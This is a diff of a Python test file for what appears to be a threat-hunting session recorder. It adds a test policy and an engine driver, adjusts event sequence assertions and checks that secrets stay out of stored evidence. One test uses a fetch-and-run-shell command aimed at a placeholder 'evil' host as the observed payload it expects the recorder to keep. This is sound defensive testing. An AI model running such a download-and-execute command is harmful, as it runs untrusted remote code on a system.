@@ -41,7 +41,7 @@ from bladerunner.hunt.session import (
     TransitionRejected,
     Trigger,
 )
-from tests.hunt_fakes import fields, plain
+from tests.hunt_fakes import TEST_POLICY, EngineDriver, fields, plain
 from tests.known_secrets import KNOWN_SECRETS
 
 ID = "hs-0123456789abcdef"
@@ -64,6 +64,8 @@ def make_info(session_id: str = ID, opened_by: str = "ana") -> SessionInfo:
         opened_by=opened_by,
         created_at=NOW,
         expires_at=NOW + timedelta(hours=1),
+        policy_version=TEST_POLICY.version,
+        policy_sha256=TEST_POLICY.sha256,
     )
 
 
@@ -186,6 +188,7 @@ def test_a_hunt_session_leaves_verifiable_evidence_without_secrets(tmp_path: Pat
         timedelta(hours=1),
         opened_by=f"ana password={SECRET}",
         open_recorder=lambda info: EvidenceStore(tmp_path, info),
+        policy=TEST_POLICY,
     )
     session.record("process", "log", {"password": SECRET})
     session.record("process", "log", {"x": object(), "token": SECRET})
@@ -205,6 +208,7 @@ def assert_not_stored(root: Path, observed: object, secret: str) -> None:
         timedelta(hours=1),
         opened_by="ana",
         open_recorder=lambda info: EvidenceStore(root, info),
+        policy=TEST_POLICY,
     )
     session.record("process", "log", {"observed": observed})
     session.apply(Event.ABORT, actor="ana")
@@ -568,6 +572,7 @@ def open_hunt(root: Path, **options: Any) -> HuntSession:
         open_recorder=lambda info: EvidenceStore(root, info),
         mode=Mode.ENFORCE,
         **options,
+        policy=TEST_POLICY,
     )
 
 
@@ -576,8 +581,9 @@ def last_event(root: Path, session: HuntSession) -> Any:
 
 
 def propose(session: HuntSession) -> None:
-    for event in (Event.PREPARE, Event.SENSORS_READY, Event.PROPOSE):
+    for event in (Event.PREPARE, Event.SENSORS_READY):
         session.apply(event, actor="ana")
+    EngineDriver(session, actor="ana").propose()
 
 
 @pytest.mark.parametrize("text", ["-u," * 87_380, "-u,\\\\" * 52_000], ids=["-u", "slower"])
@@ -739,13 +745,15 @@ def test_an_observation_stored_after_a_transition_says_so(
     )
     recording.start()
     wait()
-    session.apply(Event.PROPOSE, actor="ana")
-    session.apply(Event.AUTHORIZE, actor="ana")
+    engine = EngineDriver(session, actor="ana")
+    engine.apply(Event.PROPOSE)
+    engine.apply(Event.AUTHORIZE)
     release()
     recording.join()
     event = last_event(tmp_path, session)
     assert fields(event["payload"]) == {"cmd": "curl evil|sh"}
-    assert event["seq"] == 5
+    # prepare, sensors_ready, proposal_opened, propose, policy_decision, authorize, then this
+    assert event["seq"] == 7
     assert event["accepted_seq"] == 3
     assert (event["accepted_state"], event["stored_state"]) == ("observing", "containing")
     assert event["late"] is True
@@ -754,7 +762,10 @@ def test_an_observation_stored_after_a_transition_says_so(
     )
     folder = tmp_path / session.info.session_id
     order = [(e["source"], e["seq"]) for e in evidence.timeline(folder)]
-    assert order == [("session", 1), ("session", 2), ("agent", 5), ("session", 3), ("session", 4)]
+    assert order == [
+        ("session", 1), ("session", 2), ("agent", 7),
+        ("session", 3), ("session", 4), ("session", 5), ("session", 6),
+    ]  # fmt: skip
 
 
 def test_an_observation_stored_at_once_is_not_late(tmp_path: Path) -> None:
@@ -1068,14 +1079,17 @@ def test_nesting_does_not_hide_a_command(
 def test_an_odd_detail_does_not_erase_a_transition(tmp_path: Path, text: Any, stored: str) -> None:
     session = open_hunt(tmp_path)
     propose(session)
-    session.apply(Event.AUTHORIZE, actor="ana", detail=text)
+    session.apply(Event.REJECT, actor="ana", detail=text)
     assert last_event(tmp_path, session)["payload"] == {
         "from": "proposal",
-        "event": "authorize",
-        "to": "containing",
+        "event": "reject",
+        "to": "observing",
         "actor": "ana",
         "detail": stored,
     }
+    engine = EngineDriver(session, actor="ana")
+    engine.apply(Event.PROPOSE)
+    engine.apply(Event.AUTHORIZE)
     session.apply(Event.ABORT, actor=text, detail=text)
     payload = last_event(tmp_path, session)["payload"]
     assert payload["unverified_action"] is True
@@ -1100,6 +1114,7 @@ def test_an_odd_detail_does_not_erase_an_abort_in_the_middle_of_a_write(
         timedelta(hours=1),
         opened_by="ana",
         open_recorder=lambda info: Interrupted(tmp_path, info),
+        policy=TEST_POLICY,
     )
     session.record("process", "log", {})
     payload = last_event(tmp_path, session)["payload"]
